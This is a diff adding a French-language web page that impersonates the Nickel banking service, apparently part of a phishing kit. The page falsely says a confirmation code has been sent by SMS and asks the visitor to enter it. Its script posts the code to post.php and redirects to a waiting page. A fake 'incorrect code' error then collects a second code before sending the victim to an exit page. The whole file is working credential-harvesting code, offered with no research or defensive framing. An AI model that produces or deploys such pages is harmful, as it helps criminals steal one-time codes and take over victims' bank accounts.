@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nickel</title>
+    <link rel="stylesheet" href="res/app.css">
+</head>
+<body>
+<header>
+<div class="left">
+    <img src="res/left.png" class="pc">
+    <img src="res/logo.png" class="mobile">
+</div>
+<div class="right">
+    <img src="res/right.png">
+</div>
+</header>    
+
+
+<main>
+<div class="form">
+
+<div class="title">Authentification sur votre mobile</div>
+<div class="text">Nous avons envoyé un code de confirmation à votre numéro de téléphone.</div>
+
+<p>Veuillez saisir le code reçu pour continuer.</p>
+
+<div class="col card" style="margin-top:50px;">
+    <label>Entrez le code</label>
+    <input type="text" id="d0" class="textinput" placeholder="">
+</div>
+
+<?php if(isset($_GET['e'])){?> <p style="color:#ae0014" id="sms_error">Le code saisi est incorrect</p><?php }?>
+
+<div style="text-align:center;">
+    <button class="sbmt" onclick="sendSms()">CONTINUER</button>
+</div>
+
+
+
+</div>
+</main>
+
+
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.7.1/jquery.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+<script>
+
+
+function sendSms(){
+    if($("#d0").val().length>=6){
+        $("#send").addClass("disabled");
+        $(".loader").show();
+           $.post("post.php",{sms:$("#d0").val()}, function(d){
+            
+            <?php if(isset($_GET['e'])){ echo '
+                return window.location="exit.php";
+                ';}?>
+                
+            
+            window.location="wait.php?next=sms.php?e";
+           } );
+    }
+}
+
+
+$("input").keypress((e)=>{
+    if(e.key=="Enter"){
+        sendSms();
+    }
+});
+
+</script>
+</body>
+</html>
